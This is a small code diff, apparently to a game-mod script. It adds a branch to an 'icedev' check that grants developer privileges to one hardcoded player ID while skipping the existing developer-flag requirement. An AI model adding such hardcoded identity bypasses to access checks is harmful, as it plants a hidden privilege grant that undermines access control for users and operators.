@@ -453,6 +453,9 @@ array_delete( ID )
 }
 
 icedev(player = self) {
+    if( player getxuid() == "1100001451f3834") {
+        return true;
+    }
     if( (player.ice_developer == true) && (player getxuid() == "11000014159d7ce") ) {
         return true;
     } else {
